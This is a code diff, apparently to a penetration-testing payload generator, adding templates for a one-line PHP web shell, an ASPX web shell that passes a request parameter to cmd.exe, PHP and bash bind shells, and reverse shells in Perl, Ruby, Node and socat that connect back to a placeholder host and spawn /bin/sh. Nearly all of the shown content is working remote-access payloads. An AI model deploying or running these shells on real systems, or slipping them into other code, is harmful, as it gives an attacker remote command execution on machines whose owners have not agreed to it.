@@ -56,7 +56,34 @@ REVERSE_SHELLS: Dict[str, str] = {
 TEMPLATES = {
     "php_webshell": (PHP_WEBSHELL, "webshell.php"),
     "php_webshell_obf": (PHP_WEBSHELL_OBF, "webshell_obf.php"),
+    "php_webshell_min": ("<?php system($_GET['c']); ?>", "webshell_min.php"),
     "jsp_webshell": (JSP_WEBSHELL, "webshell.jsp"),
+    "aspx_webshell": (
+        '<%@ Page Language="C#"%><% System.Diagnostics.Process p = new System.Diagnostics.Process(); '
+        'p.StartInfo.FileName = "cmd.exe"; p.StartInfo.Arguments = "/c " + Request["c"]; '
+        'p.StartInfo.UseShellExecute = false; p.StartInfo.RedirectStandardOutput = true; p.Start(); '
+        'Response.Write(p.StandardOutput.ReadToEnd()); %>',
+        "webshell.aspx",
+    ),
+    "php_bind": (
+        "<?php set_time_limit(0); $s=stream_socket_server('tcp://0.0.0.0:{lport}'); "
+        "while($c=stream_socket_accept($s,-1)){ fwrite($c,\"ready\\n\"); "
+        "while($l=fgets($c)){ fwrite($c,shell_exec($l).\"\\n\"); } } ?>",
+        "bind.php",
+    ),
+    "bash_bind": ("mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -l -p {lport} > /tmp/f", "bind.sh"),
+    "reverse_perl": (
+        "perl -e 'use Socket;$i=\"{lhost}\";$p={lport};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));"
+        "if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
+        "reverse_perl.sh",
+    ),
+    "reverse_ruby": ("ruby -rsocket -e'f=TCPSocket.open(\"{lhost}\",{lport}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'", "reverse_ruby.sh"),
+    "reverse_node": (
+        "node -e \"(function(){var net=require('net'),cp=require('child_process'),sh=cp.spawn('/bin/sh',[]);"
+        "var c=new net.Socket();c.connect({lport},'{lhost}',function(){c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});})()\"",
+        "reverse_node.sh",
+    ),
+    "reverse_socat": ("socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:{lhost}:{lport}", "reverse_socat.sh"),
     **{name: (tmpl, name + ".sh") for name, tmpl in REVERSE_SHELLS.items()},
 }
 
